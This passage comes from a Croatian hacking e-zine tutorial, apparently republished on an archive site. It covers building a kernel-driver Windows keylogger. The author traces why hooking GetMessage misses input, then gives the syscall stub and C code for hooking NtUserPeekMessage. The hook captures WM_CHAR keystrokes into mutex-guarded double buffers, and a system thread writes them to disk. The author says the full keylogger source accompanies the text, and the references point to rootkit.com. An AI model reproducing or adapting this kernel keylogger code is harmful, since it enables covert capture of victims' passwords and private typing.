+Pri tome ne mislim da nam nedostaje mehanizam biljezenja tipki u datoteku na 
+disku. Ovakav keylogger nece raditi ocekivano. Eksperimentalnim provjeravanjem 
+jasno je da s njime ne mozemo zabiljeziti sve sto korisnik tipka. 
+Negdje smo krivo pretpostavili nesto. S GetMessage mozemo uhvatiti otprilike 
+polovicu onoga sto na tipkovnicu pisemo. Npr. Ukoliko u notpeadu pisemo tekst 
+keylogger ce bez problema zabiljeziti svaki znak. S druge strane ukoliko pisemo 
+tekst u address baru od windows explorera keylogger ne reagira. Potom opet u 
+firefoxu radi, ali ne registrira ukoliko pritiscemo tipke na desktopu itd. 
+
+Krivo smo pretpostavili da svaki program koji prihvaca unos korisnika ima bas 
+onakvu petlju za primanje poruka tj. da koristi GetMessage(). Postoje programi 
+koji uopce ne zovu GetMessage a uspjesno primaju korisnikov unos. Buduci da 
+nisam znao mehanizam koji stoji iz toga odlucio sam prouciti jedan takav 
+jednostavan program malo bolje. 
+
+Kako bi uklonio sto vise nevaznih sitnica program koji sam proucio je izrazito 
+jednostavan sto se tice korisnickog unosa. Korisnik tekst unosi u dva edit polja. 
+Postoji jedna dialog procedura koja reagira na WM_COMMAND poruku i koristi 
+GetDlgItemText() kako bi ucitala tekst koji je unesen u edit box. 
+
+Prvo cemo krenuti od GetDlgItemText. Ukoliko program pomocu te funkcije dobiva 
+unos korisnika mozemo pretpostaviti da iza nje stoji kernel funkcija koja 
+obavlja taj posao. No analizom u Olly-u i ta pretpostavka se pokazala krivom. 
+Iza GetDlgItemText ne stoji niti jedna kernel funkcija koja bi korisnikov unos 
+isporucila aplikaciji. GetDlgItemText u krajnjoj linij kopira tekst koji je 
+korisnik uneo u edit kontroli u memorijski spremnik koji dobiva kao argument. 
+Taj tekst koji je korisnik uneo se i prije poziva funkcije nalazi u adresnom 
+prostoru procesa. GetDlgItemText ga samo premjesta. 
+
+Znaci tekst dolazi programu daleko prije no sto ga mi s GetDlgItemText 
+funkcijom "pokupimo". Pitanje je kako? U takvom jednostavnom programu nemamo 
+ni svoj message loop nego sve sto imamo je dialog procedura. Ta dialog procedura 
+prima za argument poruku koju je primio dialog box i ovisno o toj poruci 
+obavlja neku radnju. 
+Ako postoji dialog procedura koja prima poruke negdje mora postojati i neki 
+message loop koji ce uzimati te poruke i isporuciti ih dialog proceduri. Takva 
+message loop postoji implicitno, nalazi se u user32.dll i ona za nas prihvaca 
+poruke. Kada se taj program pokrene on prvo pozove DialogBoxParam funkciju. Ta 
+funkcija is predloska napravi dialog box, prikaze dialog box i poziva njegovu 
+proceduru. 
+Dugim i strpljivim kretanjem kroz tu funkciju u olly-u i kroz puno funkcija koje 
+ona poziva dosao sam do djela koji se poceo ponavljati u petlji i stalno je 
+pozivao funkciju PeekMessage(). Slicilo je prilicno na message loop. A zanimljivo 
+je da je funkcija bila pozivana s zadnjim parametrom PM_REMOVE kako bi uklonila 
+poruku s message queue. Ista funkcionalnost kao i GetMessage(). 
+Prema tome mozemo zakljuciti da postoji kod unutar user32.dll koji se takoder 
+brine o unosu korisnika, ali on za message loop koristi PeekMessage(). 
+
+Nedostaje nam jos hooking funkcije PeekMessage. Cak i ne moramo previse detalja 
+znati o svakoj window controli i kako tocno message loop za njih ide, koja 
+funkcija ga poziva, sto se tocno odvija unutra. Jednostavno cemo napraviti 
+hooking i vidjeti jesmo li uspjeli. Sama tehnika je potpuno jednaka kao i za 
+GetMessage. Iza PeekMessage stoji NtUserPeekMessage() u win32k.sys drajveru. 
+U IDA-i se vidi index funkcije koji nam treba za pronalazak adrese. To je: 
+
+-------------------------------------------------------------------------------- 
+mov     eax, 11DAh 
+mov     edx, 7FFE0300h 
+call    dword ptr [edx] 
+retn    14h 
+-------------------------------------------------------------------------------- 
+
+Buduci da je tehnika hookinga potpuno jednaka (doslovno) ovdje necu davati kod 
+posebno koji obavlja taj zadatak. Kod cijelog keyloggera dostupan je uz ovaj 
+tekst, a ovdje prelazimo na sljedeci problem. 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+7. TIME - WAY OF KEEPING EVERYTHING FROM HAPPENING AT ONCE 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Nasa hook funkcija produljuje vrijeme koje program mora cekati da dobije 
+retultat native API funkcije. Zato je dobro sto krace zadrzavati se unutar nase 
+lazne funkcije i sto prije vratiti se korisnickom programu. 
+Zapisivanje u datoteku unutar nase hook funkcije mozda i nije najbolja praksa, 
+jer potrebno je otvoriti datoteku, ukoliko zelimo biti sigurni da su podaci 
+stvarno zapisani na disk moramo napraviti flush buffera i potom zatvoriti 
+datoteku. Sve to, a pogotovo dio zapisivanja na disk kosta dosta vremena. A 
+mozemo i zamisliti da bi mozda prije zapisivanja u datoteku bilo dobro 
+formatirati ispis, mozda pretraziti tipke za nekim posebnim tipkama i to na 
+poseban nacin zapisati u datoteku. 
+Zbog tih razloga bilo bi dobro kada bi nasa hook funkcija mogla samo u memoriju 
+zapisati ono sto je "uhvatila", a netko ce potom to iz memorije upisati u 
+datoteku. Taj netko bio bi jedan thread koji ce kreirati nas drajver i on moze 
+se potom neovisno izvrsavati i na koji god nacin formatirati ispis u datoteku. 
+
+Kreiranje threada nakon sto se napuni spremnik u memoriju u kojega upisujemo 
+znakove koje je nasa funkcija prihvatila ce sigurno produljiti vrijeme cekanja 
+ali znatno manje nego da nasa funkcija biljezi podatke u datoteku na disku. 
+
+Nazalost to nije jedini problem koji je potrebno rjesiti. Buduci da smo 
+napravili hooking dviju funkcija obje funkcije ce zapisivati ono sto "uhvate" u 
+zajednicki memorijski spremnik. To znaci da ce ih biti potrebno sinkronizirati 
+kako nebi sami sebe ometali i prebrisali si podatke. Kako se radi o dvije 
+funkcije za sinkronizaciju nam moze posluziti MUTEX objekt. Pomocu njega cemo 
+osigurati da onaj dio koda koji manipulira spremnikom u memoriji izvodi samo 
+jedna funkcija i to u cjelosti. 
+
+Moramo i definirati nas spremnik. Mozemo ga definirati na ovaj nacin. 
+
+-------------------------------------------------------------------------------- 
+typedef struct _KEY_DATA { 
+    ULONG CharCode; 
+    ULONG Timestamp; 
+    char  IsPeekMsg; 
+} KEY_DATA; 
+
+typedef struct _MEMBUFF { 
+    KEY_DATA Keys[NUM_KEYS]; 
+    int KeysIndex; 
+} KEYMEMBUFF, *PKEYMEMBUFF; 
+-------------------------------------------------------------------------------- 
+
+Struktura KEY_DATA predstavlja informacije koje cemo biljeziti o jednoj tipci, 
+tj. informacije o jednom znaku. Imamo njegov znakovni kod, vrijeme kada je 
+poslan na thread message queue i zadnji clan je indikator. Ukoliko je taj znak 
+"uhvatila" funkcija PeekMessage on je postavljen na 1 u suprotnom na 0. 
+
+Taj indikator nam je potreban jer u nekim situacijama i PeekMessage i GetMessage 
+ce uhvatiti isti znak (onaj koji je dosao od jednog pritiska tipke na tipkovnici) 
+tako da ukoliko dva znaka imaju isti timestamp i razlicit IsPeekMsg mozemo reci 
+da su to u biti isti znakovi koje je uhvatila i jedna i drugua funkcija. Na taj 
+nacin mozemo probati filtrirati znakove. 
+
+Druga struktura predstavlja nas spremnik u memorij koji ce drzati odreden broj 
+uhvacenih znakova. Tocnije NUM_KEYS znakova. KeysIndex nam sluzi kao index koji 
+pokazuje na prvo slobodno mjesto u polju na koje mozemo upisati sljedeci znak. 
+Na koliko postaviti NUM_KEYS? Odgovor je ne znam, nebi trebala biti prevelika 
+vrijednost kako nebi ostali bez puno znakova ukoliko se slucajno racunalo ugasi, 
+takoder premala vrijednost bi precesto kreirala dretvu koja ce pisati po disku. 
+
+Dalje nastavljamo s inicijalizacijom MUTEX objekta: 
+
+-------------------------------------------------------------------------------- 
+KMUTEX MemBuffMutex; 
+KEYMEMBUFF Buffer1, Buffer2; 
+PKEYMEMBUFF ActiveBuffer; 
+
+Buffer1.KeysIndex=Buffer2.KeysIndex=0; 
+KeInitializeMutex(&MemBuffMutex, 0); 
+ActiveBuffer=&Buffer1; 
+-------------------------------------------------------------------------------- 
+
+U ActiveBuffer se nalazi adresa onog spremnika u kojega nase hook funkcije 
+trenutno upisuju znakove koje su uhvatile. Imamo dva spremnika kako bi mogli 
+nastaviti s logiranjem znakova u jedan dok drugi nas thread upisuje u datoteku 
+na disku. 
+
+Ovako bi trebali modificirati nasu funkciju: 
+
+-------------------------------------------------------------------------------- 
+NTSTATUS NTAPI NewPeekMessage(OUT ULONG pMsg, 
+                              IN ULONG hWnd, 
+                              IN ULONG FilterMin, 
+                              IN ULONG FilterMax, 
+                              IN ULONG RemoveMsg) 
+{ 
+    NTSTATUS APIStatus, Status; 
+    PMSG MsgStruct; 
+    HANDLE WorkerThreadHandle; 
+
+    APIStatus=OldPeekMessage(pMsg, hWnd, FilterMin, FilterMax, RemoveMsg); 
+
+    MsgStruct=(PMSG)pMsg; 
+    if(MsgStruct->message==WM_CHAR) 
+    { 
+        Status=KeWaitForSingleObject((PVOID)&MemBuffMutex, 
+                                     UserRequest, KernelMode, 
+                                     FALSE, NULL); 
+        if(Status==STATUS_SUCCESS) 
+        { 
+            if(ActiveBuffer->KeysIndex==NUM_KEYS) 
+            { 
+                PsCreateSystemThread(&WorkerThreadHandle, 
+                                     THREAD_ALL_ACCESS, 
+                                     NULL, NULL, NULL, 
+                                     WorkerThread, ActiveBuffer); 
+                ZwClose(WorkerThreadHandle); 
+                ActiveBuffer=(ActiveBuffer==&Buffer1) ? &Buffer2 : &Buffer1; 
+            } 
+            ActiveBuffer->Keys[ActiveBuffer->KeysIndex].CharCode=MsgStruct->wParam; 
+            ActiveBuffer->Keys[ActiveBuffer->KeysIndex].Timestamp=MsgStruct->time; 
+            ActiveBuffer->Keys[ActiveBuffer->KeysIndex].IsPeekMsg=1; 
+            ActiveBuffer->KeysIndex++; 
+
+            KeReleaseMutex(&MemBuffMutex, FALSE); 
+        } 
+    } 
+
+    return APIStatus; 
+} 
+-------------------------------------------------------------------------------- 
+
+Ovo je kod na PeekMessage funkciju, ali gotovo istovjetan bi vrijedio i za 
+GetMessage funkciju. Nakon sto smo pozvali orginalnu funkciju i provjerili da li 
+smo dobili WM_CHAR poruku. Prvo moramo dobiti vlasnistvno nad MUTEX objektom 
+kako bi na taj nacin blokirali drugi kod koji pokusava u spremnik upisati znak. 
+Kada dobijemo vlasnistvno nad MUTEX objetkom mozemo krenuti dalje s upisivanjem. 
+Prvo provjerimo da li je trenutni spremnik mozda pun. Ako je znaci da moramo 
+kreirati thread koji ce ga zapisati na disk. Threadu dajemo adresu spremnika 
+kojega je potrebno zapisati. Potom odmah zamjenimo ActiveBuffer da pokazuje na 
+onaj drugi spremnik dok thread upisuje onaj prvi. 
+Nakon toga slobodno mozemo upisati podatke u spremnik i obvezno otpustiti 
+vlasnistvo nad MUTEX objektom. 
+
+Necemo li gore dok pokusavamo dobiti vlasnistvo nad MUTEX objektom ostati cekati 
+mozda predugo. Jer je predzadnji argument funkcije WaitForSingleObject() FALSE? 
+Nebi smjeli ostati predugo. MUTEX stiti izvrsavanje koda do poziva funkcije 
+KeReleseMutex(), a taj kod bi se trebao vrlo brzo izvrsiti. 
+
+Mozda bi dodatna optimizacija bila ta da drajver ne mora stalno kreirati thread 
+svaki puta kada ima nesto za zapisati na disk. Bilo bi dobro da thread kreira 
+odmah na pocetku a da thread onda ceka dok neki spremnik ne bude pun. Kada bude 
+pun drajver threadu signalizira i thread se probudi te zapise podatke na disk, 
+a nakon toga odmah se vrati na spavanje. 
+
+To, a i implementaciju samog threada koji ce zapisivati na disk prepustam onima 
+koji su izdrzali do kraja ovog teksta. 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+8. REFERENCE 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+[1.] Oney, Walter, Programming the Microsoft Windows Driver Model, 
+     Microsoft Press, Washington 2003 
+
+[2.] http://www.rootkit.com/vault/Clandestiny/Klog%201.0.zip 
+
+[3.] http://msdn2.microsoft.com/en-us/library/ms646267.aspx 
+
+[4.] http://msdn2.microsoft.com/en-us/library/ms644927.aspx 
+
+[5.] http://msdn2.microsoft.com/en-us/library/ms644927.aspx 
+
+[6.] http://msdn2.microsoft.com/en-us/library/ms644928.aspx 
+
+[7.] Mark E. Russinovich, David A. Solomon; 
+     Microsoft Windows Internals, Fourth Edition: Microsoft Windows Server 
+     Microsoft Press, Washington 2005 
+     Chapter 3 - System Mechanisms : Trap Dispatching 
+
+[8.] http://www.volynkin.com/sdts.htm 
+
+[9]. Mark E. Russinovich, David A. Solomon; 
+     Microsoft Windows Internals, Fourth Edition: Microsoft Windows Server 
+     Microsoft Press, Washington 2005 
+     Chapter 6 - Processes, Threads, and Jobs : Thread Internals 
+
+[10.] http://www.rootkit.com/newsread.php?newsid=137 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+9. P.S. 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Hvala svima koji su procitali tekst. Pozdravi svima koje znam... haarp, h4z4rd, 
+shatterhand, nimrod, ea, hess, MF....
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+2x04 Keyboard Hacking Pada Windows
+omega
+@eZine • 1 year ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 1
+Videogames
+@DrWatson • 9 years ago
+Le chiffrement de données EFS intégré à Windows NT 5.0 (Windows 2000)
+frenchacktext
+@SeMPai • 5 years ago
+Microsoft DirectX and Windows Media Technologies on Windows CE
+Dreamcast Windows CE
+@Dreamcast • 6 years ago
+Porting Windows 95 Programs to Windows CE
+Dreamcast Windows CE
+@Dreamcast • 6 years ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 2
+Videogames
+@DrWatson • 9 years ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 4
+Videogames
+@DrWatson • 9 years ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 3
+Videogames
+@DrWatson • 9 years ago
+How to change the Dreamcast Keyboard Language
+Dreamcast
+@Dreamcast • 4 years ago
+Revit: Keyboard Shourtcut commands
+Architecture
+@AniphaeS • 3 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
